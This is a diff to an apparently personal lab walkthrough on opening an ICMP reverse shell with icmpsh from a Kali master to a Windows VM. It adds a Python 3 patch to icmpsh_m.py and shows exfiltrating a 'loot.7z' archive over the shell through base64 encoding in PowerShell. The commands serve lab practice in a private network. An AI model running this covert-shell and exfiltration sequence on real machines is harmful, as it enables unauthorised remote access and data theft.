@@ -552,8 +552,32 @@ sudo sysctl -w net.ipv4.icmp_echo_ignore_all=1
 * Output Screenshot:
 <img width="673" height="120" alt="image" src="https://github.com/user-attachments/assets/4a3f50cf-f4e8-48ba-b7b6-efde53910f11" />
 
+7. Create a copy of the file:
+```
+cp icmpsh_m.py icmpsh_m.py.bak
+```
 
-7. Start the master. The syntax is the source IP (my Kali IP) followed by the destination IP (my Windows VM IP):
+8. Open and Edit the file:
+```
+nano ~/icmpsh/icmpsh_m.py
+```
+
+* Find line 40:
+```
+if subprocess.mswindows:
+```
+
+* Change it to:
+
+```
+if sys.platform == "win32":
+```
+
+* Output Screenshot:
+<img width="1418" height="886" alt="image" src="https://github.com/user-attachments/assets/31184277-e02f-4e36-8c7e-e4f1ad96bc1c" />
+
+
+9. Start the master. The syntax is the source IP (my Kali IP) followed by the destination IP (my Windows VM IP):
 * Commands:
 ```
 cd ~/icmpsh
@@ -562,36 +586,36 @@ cd ~/icmpsh
 ```
 sudo python3 icmpsh_m.py 10.0.17.25 10.0.17.50
 ```
-* Verify the clone
+10. Verify the clone
 
 ```
 ls ~/icmpsh
 ```
-8. Back on Windows launch the `secondary`:
+11. Back on Windows launch the `secondary`:
 * In the `C:\lab` path in command prompt type:
 ```
 icmpsh.exe -t 10.0.17.25
 ```
 
-9. Exfiltrate the archive (base64 bridge) (via icmpsh shell on Windows VM)
+12. Exfiltrate the archive (base64 bridge) (via icmpsh shell on Windows VM)
 * Produce single-line base64 with PowerShell and capture it:
 ```
 powershell -c "[Convert]::ToBase64String([IO.File]::ReadAllBytes('C:\lab\loot.7z'))"
 ```
 
-10. Copy the one long string to Kali and decode the same way (base64 -d)
-11. On Kali create `loot.b64`
+13. Copy the one long string to Kali and decode the same way (base64 -d)
+14. On Kali create `loot.b64`
 ```
 nano loot.b64
 ```
-12. Paste the Base64 string into `loot.b64` and save it.
-13. Decode it:
+15. Paste the Base64 string into `loot.b64` and save it.
+16. Decode it:
 * Command:
 ```
 base64 -d loot.b64 > loot.7z
 ```
 
-14. Verify it:
+17. Verify it:
 ```
 7z l loot.7z
 ```
